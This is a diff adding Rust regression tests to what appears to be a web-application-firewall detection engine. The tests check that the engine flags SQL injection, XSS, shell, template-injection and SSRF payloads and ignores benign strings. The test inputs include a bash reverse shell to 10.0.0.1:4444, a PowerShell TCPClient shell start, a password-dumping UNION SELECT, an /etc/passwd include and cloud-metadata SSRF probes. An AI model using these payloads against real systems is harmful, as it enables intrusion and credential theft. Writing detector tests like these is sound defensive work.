@@ -1131,22 +1131,38 @@ fn v2_2_precision_attribution_oast_and_jelly_regressions() {
         .expect("SSRF must be detected");
     assert_eq!(ssrf_path.language, Language::Ssrf);
 
-    // P2.2 Opt-in configurable SSRF OAST domains (empty by default).
-    assert!(engine.detect(b"https://abc123.oastify.com/cb").is_none());
+    // P2.2 Built-in public OAST domains (oastify.com, interact.sh, etc.) + opt-in custom domains.
+    let builtin_oast = engine
+        .detect(b"https://abc123.oastify.com/cb")
+        .expect("built-in public OAST subdomain must fire by default");
+    assert_eq!(builtin_oast.language, Language::Ssrf);
+    assert_eq!(builtin_oast.finding.tier, Tier::High);
+    assert_eq!(builtin_oast.finding.construct, "ssrf.oast_domain");
+    assert!(
+        engine.detect(b"https://not-oastify.com/cb").is_none(),
+        "must not match partial domain suffix without dot boundary"
+    );
+    assert!(
+        engine
+            .detect(b"https://abc123.corp-oast.internal/cb")
+            .is_none()
+    );
     let oast_engine = Engine::new(
         Config::default()
             .with_decode()
-            .with_ssrf_oast_domains([".oastify.com", "interact.sh"]),
+            .with_ssrf_oast_domains([".corp-oast.internal", "custom-oob.test"]),
     );
     let oast_hit = oast_engine
-        .detect(b"https://abc123.oastify.com/cb")
-        .expect("configured OAST subdomain must fire");
+        .detect(b"https://abc123.corp-oast.internal/cb")
+        .expect("configured custom OAST subdomain must fire");
     assert_eq!(oast_hit.language, Language::Ssrf);
     assert_eq!(oast_hit.finding.tier, Tier::High);
     assert_eq!(oast_hit.finding.construct, "ssrf.oast_domain");
     assert!(
-        oast_engine.detect(b"https://not-oastify.com/cb").is_none(),
-        "must not match partial domain suffix without dot boundary"
+        oast_engine
+            .detect(b"https://not-corp-oast.internal/cb")
+            .is_none(),
+        "must not match partial custom domain suffix without dot boundary"
     );
 
     // P2.3 ServiceNow Apache Commons Jelly `<g:evaluate>` / `<g2:evaluate>`.
@@ -1170,6 +1186,257 @@ fn v2_2_precision_attribution_oast_and_jelly_regressions() {
         &[
             r#"<a href="https://example.com:8443/evaluate">link</a>"#,
             "<g:evaluated>ok</g:evaluated>",
+        ],
+    );
+}
+
+#[test]
+fn v2_3_precision_and_recall_regressions() {
+    // Group 1: BlazeHTTP & real-world benign FP elimination.
+    assert_benign(
+        Language::Sql,
+        &[
+            "union select 关键字怎么用",
+            "The union select members from each department to form a committee.",
+            "Unexpected token '<';url:https://example.com/app.js",
+            r#"Unexpected token '<', "<!doctype "... is not valid JSON"#,
+        ],
+    );
+    // Raw gzip / binary bodies must not trigger SQLi.
+    let gzip_payload = b"\x1f\x8b\x08\x00\x00\x00\x00\x00\x00\x03' or 1=1--";
+    assert!(wafi_semantic::sql::detect(gzip_payload).is_none());
+    // Real UNION SELECT SQLi must still fire at High.
+    assert_detects(
+        Language::Sql,
+        &[
+            ("1 UNION SELECT 1,2,3--", Tier::High, "sql.union_select"),
+            (
+                "' UNION SELECT username,password FROM users--",
+                Tier::High,
+                "sql.union_select",
+            ),
+        ],
+    );
+    // Redis SCRIPT LOAD exact arity (3 tokens) avoids browser JS error telemetry FPs.
+    assert_benign(
+        Language::NoSql,
+        &["SCRIPT load fail: https://cdn-go.cn/aegis/aegis-sdk/latest/aegis.min.js"],
+    );
+    assert_detects(
+        Language::NoSql,
+        &[(
+            "SCRIPT LOAD \"return redis.call('get','k')\"",
+            Tier::High,
+            "nosql.redis_command",
+        )],
+    );
+
+    // Group 2: Decoder confusables + XSS compiler-frontend upgrades.
+    let engine = Engine::new(Config::default().with_decode());
+    let circled = engine
+        .detect("http://ⓛⓞⓒⓐⓛⓗⓞⓢⓣ/admin".as_bytes())
+        .expect("circled localhost must decode and trigger SSRF");
+    assert_eq!(circled.language, Language::Ssrf);
+    let ideographic_dot = engine
+        .detect("http://127。0。0。1/admin".as_bytes())
+        .expect("ideographic dot loopback must decode and trigger SSRF");
+    assert_eq!(ideographic_dot.language, Language::Ssrf);
+
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                "<scr<!--comment-->ipt>alert(1)</script>",
+                Tier::High,
+                "xss.script_tag",
+            ),
+            (
+                "<!--><script>alert(1)</script>-->",
+                Tier::High,
+                "xss.script_tag",
+            ),
+            (r#"alert(1)"></script>"#, Tier::High, "xss.script_tag"),
+            (
+                "new Function`al\\x65rt\\x281\\x29`",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            ("setTimeout('ale'+'rt(2)')", Tier::High, "xss.js_breakout"),
+            ("setInterval('ale'+'rt(10)')", Tier::High, "xss.js_breakout"),
+            (
+                "setTimeout`alert\\u00281\\u0029`",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            ("[7].map(alert)", Tier::High, "xss.js_breakout"),
+            ("Set.constructor`alert(1)`", Tier::High, "xss.js_breakout"),
+            (
+                "Set.constructor('ale'+'rt(13)')();",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            (
+                "[].filter.constructor('ale'+'rt(4)')()",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            (
+                "open('java'+'script:ale'+'rt(11)')",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            ("'te' * alert('*') * 'xt'", Tier::High, "xss.js_breakout"),
+            ("'te' in alert('in') in 'xt'", Tier::High, "xss.js_breakout"),
+            (
+                r"document.location='java\tscript:alert(1)'",
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+        ],
+    );
+
+    // Group 3: Shell & Template parser upgrades.
+    assert_detects(
+        Language::Shell,
+        &[
+            (";{id}", Tier::High, "shell.command_chain"),
+            (
+                "python3 -c 'import os; os.system(\"id\")'",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "perl -e 'system(\"id\")'",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "ruby -rsocket -e 'exit if fork'",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "php -r 'system(\"id\");'",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "awk 'BEGIN {system(\"id\")}'",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "reg query HKLM\\SOFTWARE\\Microsoft",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "type C:\\Windows\\win.ini",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+                Tier::High,
+                "shell.redirection",
+            ),
+            (
+                r#"{"mtu": "; bash -c \"id\""}"#,
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "$c = New-Object System.Net.Sockets.TCPClient('10.0.0.1',4444)",
+                Tier::High,
+                "shell.powershell",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Shell,
+        &[
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) { id }",
+            r#"{"sensor_data":"2;0;4539969;yex^Y=u6;)ZZc(9Yt@GenjWCfTI<qKyp5-E.*vIg}j|cZ8=J&R*op>YiTI*q{fzem1h~m`UYJix?SEV n&`%!qU4X*"}"#,
+        ],
+    );
+
+    assert_detects(
+        Language::Template,
+        &[
+            (
+                r#"{"x":"{{\";\".join(().__class__.__base__.__subclasses__())}}"}"#,
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            ("#set($x=7*7)$x", Tier::Medium, "template.probe"),
+            ("{% debug %}", Tier::Medium, "template.probe"),
+            (
+                "{{ request.user.signer.key }}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                "{{groovy}}println('id'.execute().text){{/groovy}}",
+                Tier::High,
+                "template.directive_exec",
+            ),
+            (
+                "<!--#include virtual=\"/etc/passwd\"-->",
+                Tier::High,
+                "template.ssi_directive",
+            ),
+            (
+                "<!--#set var=\"x\" value=\"1\"-->",
+                Tier::High,
+                "template.ssi_directive",
+            ),
+            ("${{<%[%'\"}}\\.", Tier::High, "template.probe"),
+            ("<?php system('id'); ?>", Tier::High, "template.php_tag"),
+        ],
+    );
+
+    // Group 4: SSRF built-in OAST (URL + bare header/path), DNS rebinding, NUL truncation.
+    assert_detects(
+        Language::Ssrf,
+        &[
+            ("xyz123.oastify.com", Tier::High, "ssrf.oast_domain"),
+            ("abc.oast.pro", Tier::High, "ssrf.oast_domain"),
+            ("oast.example.invalid", Tier::High, "ssrf.oast_domain"),
+            (
+                r"/\oast.example.invalid/apache",
+                Tier::High,
+                "ssrf.oast_domain",
+            ),
+            (
+                "http://localhost.localdomain/admin",
+                Tier::High,
+                "ssrf.loopback",
+            ),
+            (
+                "http://127.0.0.1.evil.example/a",
+                Tier::High,
+                "ssrf.loopback",
+            ),
+            (
+                "http://169.254.169.254.evil.example/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            (
+                "http://make-127-0-0-1-rebind-169-254-169-254-rr.1u.ms/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            ("http://127.0.0.1%00.evil.com/", Tier::High, "ssrf.loopback"),
+        ],
+    );
+    assert_benign(
+        Language::Ssrf,
+        &[
+            "www.google.com",
+            "toast.pro",
+            "not-oastify.com",
+            "https://example.com/127.0.0.1/status",
         ],
     );
 }
